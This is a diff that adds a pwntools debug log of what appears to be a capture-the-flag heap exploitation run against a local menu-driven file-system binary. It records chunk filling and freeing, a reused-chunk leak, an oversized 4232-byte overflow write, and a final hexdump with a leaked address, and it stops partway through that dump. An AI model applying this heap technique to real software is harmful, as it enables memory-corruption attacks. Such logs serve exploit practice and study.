@@ -1,0 +1,805 @@
+[x] Starting local process './ld-linux-x86-64.so.2' argv=[b'./ld-linux-x86-64.so.2', b'./prob']  env={b'LD_PRELOAD': b'./libc.so.6'} 
+[+] Starting local process './ld-linux-x86-64.so.2' argv=[b'./ld-linux-x86-64.so.2', b'./prob']  env={b'LD_PRELOAD': b'./libc.so.6'} : pid 556
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0xa bytes:
+    b'dir slot: '
+[DEBUG] Sent 0x2 bytes:
+    b'0\n'
+[DEBUG] Received 0x6 bytes:
+    b'name: '
+[DEBUG] Sent 0x5 bytes:
+    b'root\n'
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'4\n'
+[DEBUG] Received 0xa bytes:
+    b'dir slot: '
+[DEBUG] Sent 0x2 bytes:
+    b'0\n'
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'0\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'A' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'B' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'C' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'D' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'4\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'E' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'5\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'F' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'6\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'G' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'7\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'H' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'8\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'I' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'0\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : BBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBB\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : CCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCC\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : DDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDD\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'4\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : EEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEE\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'5\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'6\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : GGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGGG\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'7\n'
+[DEBUG] Received 0x13c bytes:
+    b'mode    : 644\n'
+    b'chksum  : 00000000\n'
+    b'size    : 120\n'
+    b'data    : HHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHHH\n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0xa bytes:
+    b'dir slot: '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x6 bytes:
+    b'name: '
+[DEBUG] Sent 0x9 bytes:
+    b'AAAABBBB\n'
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'7\n'
+[DEBUG] Received 0xca bytes:
+    b'mode    : 10120240501\n'
+    b'chksum  : 42424242\n'
+    b'size    : 0\n'
+    b'data    : \n'
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'0\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'T' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'T' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'2\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'T' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'T' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'4\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'T' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'5\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'T' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'6\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x4 bytes:
+    b'120\n'
+[DEBUG] Sent 0x78 bytes:
+    b'T' * 0x78
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0xa bytes:
+    b'file idx: '
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x6 bytes:
+    b'size: '
+[DEBUG] Sent 0x5 bytes:
+    b'4232\n'
+[DEBUG] Sent 0x1088 bytes:
+    b'CCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDD'
+[DEBUG] Received 0x8a bytes:
+    b'\n'
+    b'1. write   (write file)\n'
+    b'2. read    (read file, removes)\n'
+    b'3. mkdir   (create dir)\n'
+    b'4. cd      (switch dir)\n'
+    b'5. ls      (list dirs)\n'
+    b'6. exit\n'
+    b'$ '
+[DEBUG] Sent 0x2 bytes:
+    b'5\n'
+[DEBUG] Received 0xa7 bytes:
+    00000000  64 20 20 5b  30 5d 20 72  6f 6f 74 20  20 2a 0a 64  │d  [│0] r│oot │ *·d│
+    00000010  20 20 5b 31  5d 20 70 9d  31 6c 96 7e  0a 0a 31 2e  │  [1│] p·│1l·~│··1.│
+    00000020  20 77 72 69  74 65 20 20  20 28 77 72  69 74 65 20  │ wri│te  │ (wr│ite │
+    00000030  66 69 6c 65  29 0a 32 2e  20 72 65 61  64 20 20 20  │file│)·2.│ rea│d   │
+    00000040  20 28 72 65  61 64 20 66  69 6c 65 2c  20 72 65 6d  │ (re│ad f│ile,│ rem│
+    00000050  6f 76 65 73  29 0a 33 2e  20 6d 6b 64  69 72 20 20  │oves│)·3.│ mkd│ir  │
+    00000060  20 28 63 72  65 61 74 65  20 64 69 72  29 0a 34 2e  │ (cr│eate│ dir│)·4.│
+    00000070  20 63 64 20  20 20 20 20  20 28 73 77  69 74 63 68  │ cd │    │ (sw│itch│
+    00000080  20 64 69 72  29 0a 35 2e  20 6c 73 20  20 20 20 20  │ dir│)·5.│ ls │    │
+    00000090  20 28 6c 69  73 74 20 64  69 72 73 29  0a 36 2e 20  │ (li│st d│irs)│·6. │
